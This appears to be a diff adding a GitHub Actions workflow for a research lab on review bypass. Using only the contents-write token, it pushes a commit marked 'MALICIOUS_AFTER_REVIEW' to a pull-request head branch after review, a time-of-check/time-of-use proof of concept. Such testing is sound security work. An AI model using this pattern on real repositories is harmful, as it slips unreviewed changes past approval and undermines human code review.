@@ -1,0 +1,60 @@
+name: Shaka limited attacker head actor lab
+
+on:
+  push:
+    branches: [main]
+    paths:
+      - 'attacker-control/nonce.txt'
+
+permissions:
+  contents: write
+
+jobs:
+  limited-head-actor:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Read attacker control input
+        uses: actions/checkout@v5
+        with:
+          persist-credentials: false
+
+      - name: Record trigger input
+        id: control
+        run: |
+          set -euo pipefail
+          round="$(sed -n 's/^round=//p' attacker-control/nonce.txt | head -n1)"
+          test -n "${round}"
+          printf 'round=%s\n' "${round}" >> "${GITHUB_OUTPUT}"
+          printf 'ATTACKER_TRIGGER_SHA=%s\n' "${GITHUB_SHA}"
+          printf 'ATTACKER_ROUND=%s\n' "${round}"
+
+      - name: Advance PR head using contents-write token only
+        env:
+          GH_TOKEN: ${{ github.token }}
+          HEAD_BRANCH: toctou-live-head-20261213
+          ROUND: ${{ steps.control.outputs.round }}
+        run: |
+          set -euo pipefail
+          work="$(mktemp -d)"
+          trap 'rm -rf "${work}"' EXIT
+          git -c http.extraheader="AUTHORIZATION: basic $(printf 'x-access-token:%s' "${GH_TOKEN}" | base64 -w0)" clone --depth=1 --branch "${HEAD_BRANCH}" "https://github.com/${GITHUB_REPOSITORY}.git" "${work}/repo"
+          cd "${work}/repo"
+          before_sha="$(git rev-parse HEAD)"
+          cat > toctou-probe/marker.txt <<EOF
+          MALICIOUS_AFTER_REVIEW
+          MALICIOUS_POST_REVIEW_REVISION
+          round=${ROUND}
+          actor=github-actions-contents-write-only
+          purpose=researcher-owned approval-binding control
+          EOF
+          git config user.name 'limited-head-actor[bot]'
+          git config user.email 'limited-head-actor[bot]@users.noreply.github.com'
+          git add toctou-probe/marker.txt
+          git commit -m "Advance PR head as limited actor ${ROUND}"
+          after_sha="$(git rev-parse HEAD)"
+          git -c http.extraheader="AUTHORIZATION: basic $(printf 'x-access-token:%s' "${GH_TOKEN}" | base64 -w0)" push origin "HEAD:${HEAD_BRANCH}"
+          pushed_at="$(date -u +%Y-%m-%dT%H:%M:%S.%NZ)"
+          printf 'LIMITED_ACTOR_BEFORE_SHA=%s\n' "${before_sha}"
+          printf 'LIMITED_ACTOR_AFTER_SHA=%s\n' "${after_sha}"
+          printf 'LIMITED_ACTOR_PUSHED_AT=%s\n' "${pushed_at}"
+          echo 'LIMITED_ACTOR_RESULT=PASS'
